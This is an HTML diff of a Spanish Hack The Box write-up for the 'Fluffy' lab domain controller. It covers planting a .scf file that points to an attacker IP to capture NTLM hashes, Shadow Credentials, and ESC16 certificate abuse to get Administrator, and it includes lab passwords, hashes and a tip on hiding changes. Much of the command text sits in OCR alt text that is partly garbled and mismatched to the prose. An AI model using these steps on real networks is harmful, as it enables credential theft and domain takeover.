@@ -1,0 +1,216 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Fluffy - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Fluffy, an easy Hack The Box machine: a writable IT share, NTLM coercion, Shadow Credentials, and ESC16 on the CA up to Domain Admin.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Fluffy</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-18">agosto 18, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>26 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">NTLM Coercion</span>
+                <span class="writeup-tag">Shadow Credentials</span>
+                <span class="writeup-tag">ADCS</span>
+                <span class="writeup-tag">ESC16</span>
+                <span class="writeup-tag">BloodHound</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/fluffy/fluffy.png" alt="Fluffy" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconocimiento</h2>
+<p>Fluffy es un controlador de dominio y empezamos con una cuenta válida: <code>j.fleischman</code> / <code>J0elTHEM4n1990!</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/01.png" alt="nmap -p53,88,139,389,445,464,593,636,3268,3269,5985,9389,49667,49681,49682,49683,49704,6" width="1439" height="843" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/02.png" alt="ubject Alternative Name: othername 1.3.6.1.4.1.311.25.1: :unsupported, DNS:DCO1.fluffy.h" width="1029" height="98" loading="lazy" decoding="async"></figure>
+<p>Los shares de SMB son el primer sitio. Uno, <code>IT</code>, es escribible por nuestro usuario, algo poco habitual y por tanto interesante:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/03.png" alt=") smbmap -u j.fleischman -p &#x27;J0elTHEM4n1990!&#x27; -H 10.10.11.69" width="1129" height="305" loading="lazy" decoding="async"></figure>
+<p>Dentro hay un aviso de actualización, un paquete de KeePass 2.58, un instalador de Everything y un PDF con CVEs. Alguien nos dejó una lista de la compra:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/04.png" alt="smbclient \\\\10.10.11.69\\IT -U &#x27;fluffy.htb/j.fleischman%0elTHEM4n1990!" width="1018" height="317" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/05.png" alt="sl v 1 of2 — + Automatic Zoom v" width="1666" height="995" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/06.png" alt="e Confirm completion and validate system stability after patching." width="1095" height="802" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/07.png" alt="Please reach out to the Infrastructure Department at 3 infrastructure@fluffy.htb" width="1047" height="208" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/08.png" alt="hifps /Avwnw.voidiools.com - Traduci esta pigina £" width="958" height="765" loading="lazy" decoding="async"></figure>
+<p>Lo descargamos todo y descomprimimos el archivo de KeePass:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/09.png" alt="Todo Videos Imagenes Noticias Videoscortos Web Libros Ms +" width="1127" height="845" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/10.png" alt="p7zip Version 16.02 (locale=es_MX.UTF-8,Utf16=on,HugeFiles=on,64 bits,128 CPUs AMD Ryzen 5" width="1517" height="850" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/11.png" alt="An attacker who has write access to the KeePass configuration file can modify it and injec" width="1299" height="515" loading="lazy" decoding="async"></figure>
+<p>Enumeramos usuarios y comprobamos qué cuentas son roastables:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/12.png" alt="* Windows 10 / Server 2019 Build 17763 (name:DC@1) (domain:fluffy.htb) (signing:True) (S" width="1745" height="380" loading="lazy" decoding="async"></figure>
+<p>No hay objetivos AS-REP, pero sí cuentas Kerberoastables: <code>winrm_svc</code> y <code>ldap_svc</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/13.png" alt="Impacket v0.13.0.dev0+20250801.113918.849c74b7 - Copyright Fortra, LLC and its affiliated" width="1064" height="304" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/14.png" alt="ADCS/ca. fluffy.htb ca_svc CN=Service Accounts,CN=Users,DC=fluffy,DC: htb 2025-04- 17 12:0" width="1573" height="314" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/15.png" alt="Impacket v0.13.0.dev0+20250801.113918.849c74b7 - Copyright Fortra, LLC and its affiliated" width="1907" height="553" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/16.png" alt="LDAP/Idap fluffy.htb 1ldap_svc CN=Service Accounts,CN=Users,DC=fluffy,DC=htb 2025-04-17 12" width="1919" height="621" loading="lazy" decoding="async"></figure>
+<p>ldapdomaindump nos da la foto completa del dominio:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/17.png" alt="ldapdomaindump -u &#x27;fluffy.htb\j.fleischman&#x27; -p &#x27;J0elTHEM4n1990!&#x27; 10.10.11.69" width="909" height="248" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/18.png" alt="-8 Import bookmarks... JParrot 05  Hack The Box J OSINT Services JVuln DB J Privacy a" width="1909" height="585" loading="lazy" decoding="async"></figure>
+<p>Intentamos crackear los tickets de servicio, pero ninguno cae:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/19.png" alt="OpenCL API (OpenCL 3.0 PoCL 3.1+debian Linux, None+Asserts, RELOC, SPIR, LLVM 15.0.6, SLEE" width="1556" height="750" loading="lazy" decoding="async"></figure>
+
+<h2 id="scf">Coaccionar un hash con un archivo malicioso</h2>
+<p>Como el share IT es escribible, podemos dejar archivos donde otros usuarios los abrirán. Un archivo <code>.scf</code> es un clásico: cuando Explorer renderiza la carpeta resuelve una ruta de icono, y esa ruta puede ser un share UNC apuntando a nosotros:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/20.png" alt="IconFile=\\10.10.15.17\share\test. ico" width="618" height="275" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/21.png" alt="Everything-1.4.1.1026.x64.zip" width="805" height="349" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/22.png" alt="putting file malious.scf as \KeePass-2.58\malious.scf (0.1 kb/s) (average 0.1 kb/s)" width="1021" height="174" loading="lazy" decoding="async"></figure>
+<p>Lanzamos Responder y esperamos. Aparece un hash de <code>p.agila</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/23.png" alt="BPLUEFY.HTB SERVICE ACCOUNTS" width="1106" height="520" loading="lazy" decoding="async"></figure>
+<p>Crackea, y obtenemos la contraseña de <code>p.agila</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/24.png" alt="John Coffey John Coffey j.coffey ?;oggs ‘1&#x27;;09’:: 0 DONT EXPIRE_PASSWD, NORMAL ACCOUNT" width="1919" height="183" loading="lazy" decoding="async"></figure>
+
+<h2 id="groups">Abuso de grupos y Shadow Credentials</h2>
+<p>BloodHound da la ruta. p.agila pertenece a <strong>Service Account Managers</strong>, y ese grupo tiene derechos sobre el grupo <strong>Service Accounts</strong>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/25.png" alt="Fix Released : Changes from 2.53 to 2.53.1:" width="891" height="148" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/26.png" alt="« Concepto: Se trata de una vulnerabilidad en Windows File Explorer" width="723" height="504" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/27.png" alt="Here, you will find a curated list of external links that provide in-depth information, pr" width="1076" height="347" loading="lazy" decoding="async"></figure>
+<p>Añadimos a p.agila a Service Accounts:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/28.png" alt="exploit.py: error: the following arguments are required: -i/--ip" width="1376" height="446" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/29.png" alt="putting file malicious.zip as \malicious.zip (0.2 kb/s) (average 0.2 kb/s)" width="1919" height="776" loading="lazy" decoding="async"></figure>
+<p>Los miembros de Service Accounts tienen <strong>GenericWrite</strong> sobre <code>winrm_svc</code>. Kerberoasting no funcionó, así que usamos la escritura para Shadow Credentials con certipy:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/30.png" alt="* Create more work items to make use of your parallelization power" width="1919" height="784" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/31.png" alt="ERVICE ACCOUNT MANAGERS@FLUFFY.HTB" width="716" height="687" loading="lazy" decoding="async"></figure>
+<p>Eso nos da el hash NTLM de winrm_svc:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/32.png" alt="» net rpc group members Service Accounts -U FLUFFY.HTB/p.agila&#x27;" width="1215" height="256" loading="lazy" decoding="async"></figure>
+<p>Y una shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/33.png" alt=") certipy shadow auto -dc-ip 10.10.11.69 -u p.agila@fluffy.htb -account &#x27;winrm_svc&#x27; -p pro" width="1428" height="498" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/34.png" alt="WINRM 10.10.11.69 5985 DCO1 *1 Windows 10 / Server 2019 Build 17763 (name:DC@1) (domain:" width="1349" height="146" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/35.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1499" height="369" loading="lazy" decoding="async"></figure>
+<p>También tenemos GenericWrite sobre <code>ca_svc</code> y <code>ldap_svc</code>, así que cogemos sus hashes, ya que la cuenta de la CA es útil para abusar de certificados:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/36.png" alt="MUNTS@F" width="1039" height="653" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/37.png" alt="Info: Uploading /home/lordvortex/Academia/maquinas/maquina/content/Whisker.exe to C:\Temp\" width="1200" height="236" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/38.png" alt="* No pass was provided. The certificate will be stored with the password Ugq4xcPLygBVIJ9" width="1916" height="759" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/39.png" alt="CLh+1jFJx5gAah+wv8g1K6Nm3tHk cGHmUaeBIoVHDVR3uT5Ep/ jGoc+dL9iw610wnfDqeOMdSco2SBS FNEtUERK" width="1917" height="765" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/40.png" alt="MOELUNLS LT VROGHILLFEESSRLOTOY UoUT 1oL  F NUCSSISIREL J 132 LU £acIOVEVVL LR TN aoaw! ¥" width="1220" height="837" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/41.png" alt="SMB 10.10.11.69 445 DCO1 * Windows 10 / Server 2019 Build 17763 (name:DCO1) (domain:fluf" width="1644" height="173" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/42.png" alt="SMB 10.10.11.69 445 DCO1 * Windows 10 / Server 2019 Build 17763 (name:DCO1) (domain:fluf" width="1636" height="145" loading="lazy" decoding="async"></figure>
+
+<h2 id="deadends">Callejones sin salida</h2>
+<p>La enumeración de certificados con la cuenta de la CA no muestra plantillas vulnerables evidentes:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/43.png" alt="» certipy find -u ca_svc -hashes :CAOF4F9E9EBBA092ADDF53BBO3FC98C8 -dc-ip 10.10.11.69 -std" width="1246" height="128" loading="lazy" decoding="async"></figure>
+<p>Abrimos shell como p.agila y enumeramos ACLs con PowerView. Nada nuevo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/44.png" alt="* wWarning: The logon for user &#x27;p.agila&#x27; is limited. Use the flag combination --bypass-u" width="1555" height="804" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/45.png" alt="*Evil-WinRM* PS C:\Temp Find-InterestingDomainAcls" width="712" height="203" loading="lazy" decoding="async"></figure>
+<p>Puertos y LaZagne no dan nada interesante:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/46.png" alt="TCP 0.0.0.0:135 0.0.0.0:0 LISTENING 920" width="972" height="895" loading="lazy" decoding="async"></figure>
+<p>PowerUp sugiere un secuestro de DLL en una ruta escribible de WindowsApps, pero en la práctica no funciona:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/47.png" alt="https://book . hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/ind" width="1211" height="176" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/48.png" alt="C:\Windows\System32\config\RegBack\system Found!" width="593" height="140" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/49.png" alt="ModifiablePath  : C:\Users\winrm_svc\AppData\Local\Microsoft\WindowsApps" width="1250" height="389" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/50.png" alt="C:\Users\winrm_svc\AppData\Local\Microsoft\WindowsApps\wlbsctrl.dll x64 Users\winrm_svc\Ap" width="1919" height="238" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/51.png" alt="*Evil-WinRM* PS C:\Temp net user" width="721" height="278" loading="lazy" decoding="async"></figure>
+<p>Las auditorías de SharpUp también están vacías:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/52.png" alt="*Evil-WinRM* PS C:\Temp .\SharpUp.exe audit" width="647" height="126" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/53.png" alt="X Unhandled exception in ModifiableServiceRegistryKeys: Exception has been thrown by the" width="1281" height="538" loading="lazy" decoding="async"></figure>
+<p>La versión de .NET Framework es 4.7.2 y Everything es 1.4.1; miramos ambas, pero nada cuaja:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/54.png" alt="lerramientas l Clases  Cursos l Bugbounty  EJPT  OSINT  Vulnerabilities  Privilege" width="903" height="747" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/55.png" alt="*Evil-WinRM* PS C:\Temp Get-LocalGroupMember Network Configuration Operators 2$null" width="960" height="120" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/56.png" alt="*Evil-WinRM* PS C:\Program Files (x86)\Microsoft.NET dir" width="1576" height="696" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/57.png" alt="wulnerabilities can allow attackers to take control of systems, execute arbitrary" width="765" height="486" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/58.png" alt="*  CVE-2019-0613 — RCE al procesar archivos con marcado malicioso;" width="752" height="626" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/59.png" alt="Todo Videos Videoscortos Imigenes Notias Web Libros Mas +" width="917" height="452" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/60.png" alt="voidtools Everything Privilege Escalation via Malicious urimon." width="1493" height="461" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/61.png" alt="** DISPUTADO ** voidtools Todo lo anterior a 1.4.1 Beta Nightly" width="1552" height="256" loading="lazy" decoding="async"></figure>
+
+<h2 id="esc16">ESC16</h2>
+<p>Los certificados siguen dándonos vueltas: ¿por qué la máquina nos daría la cuenta de servicio de la CA si no fuera por ahí? Actualizamos certipy y enumeramos de nuevo:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/62.png" alt="pip install certipy-ad" width="1639" height="261" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/63.png" alt=") certipy find -username ca_svc -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 -dc-ip 10.10.11." width="1259" height="427" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/64.png" alt=") cat 20250820060449 Certipy.txt" width="1074" height="699" loading="lazy" decoding="async"></figure>
+<p>Sigue siendo ruidoso desde Linux, así que subimos la build de Windows y la ejecutamos en la víctima:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/65.png" alt="This will fetch and install the latest release. It&#x27;s a good idea to periodically update, a" width="1300" height="342" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/66.png" alt="*Evil-WinRM* PS C:\Temp .\Certipy.exe find -u ca_svc -hashes :CAOF4AF9E9EB8BA092ADDF53BBO" width="1375" height="524" loading="lazy" decoding="async"></figure>
+<p>Esta vez reporta <strong>ESC16</strong>: la extensión de seguridad está deshabilitada globalmente en la CA. Cuando una CA tiene ese OID en su política, emite certificados sin la extensión SID, lo que permite suplantación por UPN: la misma idea que ESC9, pero global:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/67.png" alt="*Evil-WinRM* PS C:\Temp type 20250820035047 _Certipy.txt" width="1467" height="753" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/68.png" alt="sZOID_NTDS_CA_SECURITY_EXT (OID 1.3.6.1.4.1.311.25.2 ) security extension in all certifica" width="1349" height="692" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/69.png" alt="PolicyModuleName ), every certificate issued by this CA will lack this SID security exte" width="1151" height="158" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/70.png" alt="binding ( StrongCertificateBindingEnforcement registry key value is not 2 ), they will fal" width="1184" height="239" loading="lazy" decoding="async"></figure>
+<p>Confirmamos el valor de registro que controla el mapeo fuerte:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/71.png" alt="*Evil-WinRM* PS C:\Temp Get-ItemProperty -Path HKLM:\SYSTEM\CurrentControlSet\Services\K" width="1452" height="338" loading="lazy" decoding="async"></figure>
+<p>La explotación es exactamente el flujo de ESC9. Cambiamos el UPN de la cuenta objetivo a <code>administrator</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/72.png" alt="SID security extension - is the same. The important difference is that for ESC16, any cert" width="1195" height="212" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/73.png" alt="+ CategoryInfo : NotSpecified: (Certipy v5.0.3 - by Oliver Lyak (ly4k):String) , RemoteE" width="1760" height="205" loading="lazy" decoding="async"></figure>
+<p>Pedimos un certificado de una plantilla que permita autenticación de cliente (la plantilla <code>User</code> sirve):</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/74.png" alt="from the issued certificate, regardless of the template&#x27;s specific settings for this exten" width="1185" height="482" loading="lazy" decoding="async"></figure>
+<p>Después revertimos el UPN a su valor original para que nada parezca raro:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/75.png" alt="*Evil-WinRM* PS C:\Temp .\Certipy.exe find -u ca_svc -hashes :CAOF4AF9E9EBBA092ADDF53BBO3" width="1296" height="78" loading="lazy" decoding="async"></figure>
+<p>El primer intento desde Windows dio problemas al pedir el TGT, y desde Linux la vía del hash falla porque el puerto 135 no está expuesto. La solución es obtener primero un TGT y usar Kerberos para la petición:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/76.png" alt="Certificate Authorities" width="915" height="856" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/77.png" alt=") certipy account -u &#x27;p.agila@fluffy.htb&#x27; -password prometheusx-303 -dc-ip &#x27;10.10.11.69&#x27; -" width="1459" height="240" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/78.png" alt="certipy req -u winrm_svc@fluffy.htb -hashes :CAOF4F9E9EBBAG92ADDF53BBO3FCI8CE -dc-ip &#x27;10" width="1727" height="250" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/79.png" alt="certificates ®@Certify.exe W@Certipy.exe Hchisel.exe Jcredentials E@nc.exe ERubeus.exe W" width="1793" height="231" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/80.png" alt="export KRB5CCNAME=/home/lordvortex/Academia/maquinas/maquina/content/winrm_svc.ccache" width="1139" height="136" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/81.png" alt="- Got error: Kerberos SessionError: KDC_ERR_S_PRINCIPAL_UNKNOWN(Server not found in Kerb" width="1180" height="196" loading="lazy" decoding="async"></figure>
+<p>Con el ccache en su sitio, la petición del certificado pasa:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/82.png" alt="- Got error while trying to request certificate: code: 0x80094011 - CERTSRV_E_ENROLL_DEN" width="1862" height="266" loading="lazy" decoding="async"></figure>
+<p>Revertimos el UPN:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/83.png" alt=") certipy account -u &#x27;p.agila@fluffy.htb&#x27; -password prometheusx-303 -dc-ip &#x27;10.10.11.69&#x27; -" width="1542" height="235" loading="lazy" decoding="async"></figure>
+<p>Pedimos el certificado otra vez con Kerberos:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/84.png" alt=") certipy req -k -dc-ip 10.10.11.69 -target DCO1.fluffy.htb -ca fluffy-DCO1-CA -template U" width="1124" height="316" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/85.png" alt="Eerttpy account -u &#x27;b.aatla@fldffy.htb&#x27; -password prometheusx-303 —Ec—tp &#x27;10.10.11.69 -" width="1416" height="228" loading="lazy" decoding="async"></figure>
+<p>Y nos autenticamos con el PFX. Certipy devuelve el hash de Administrator:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/86.png" alt="certipy auth -dc-ip 10.10.11.69 -pfx administrator.pfx -username administrator -domain f" width="1244" height="337" loading="lazy" decoding="async"></figure>
+<p>Lo validamos y conseguimos shell:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/87.png" alt="SMB 10.10.11.69 445 DCO1 * Windows 10 / Server 2019 Build 17763 (name:DCO1) (domain:fluf" width="1657" height="153" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/fluffy/88.png" alt="Impacket v0.13.0.dev0+20250801.113918.849c74b7 - Copyright Fortra, LLC and its affiliated" width="1103" height="443" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Por qué ESC16 da Administrator</h2>
+<p>Normalmente un certificado incluye un SID y el KDC comprueba que coincida con la cuenta que se autentica. Deshabilitar la extensión de seguridad elimina esa comprobación: el certificado solo lleva un UPN y el KDC se lo cree. Si podemos poner el UPN de otra cuenta a <code>administrator</code>, y GenericWrite nos lo permite, la CA emite un certificado "para" Administrator y el KDC lo acepta.</p>
+
+        </div>
+  </article>
+</body>
+</html>
